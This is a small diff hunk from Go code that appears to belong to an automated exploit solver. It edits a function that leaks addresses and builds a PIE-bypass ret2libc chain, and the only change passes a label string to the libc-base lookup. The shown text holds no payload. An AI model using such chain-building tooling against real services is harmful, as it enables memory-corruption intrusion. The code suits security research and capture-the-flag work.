@@ -278,7 +278,7 @@ func (s *solver) leakThenPieRet2libc(ctx context.Context, pos, off int, popRdiOf
 		return false, nil
 	}
 	resp := conn.RecvUntilIdle(s.idle())
-	base, ok := s.libcBaseFor(parseLeaks(string(resp)), syms) // establishes/reuses the libc base
+	base, ok := s.libcBaseFor(parseLeaks(string(resp)), syms, "chain_leak_pie_ret2libc") // establishes/reuses the libc base
 	if !ok {
 		return false, nil
 	}
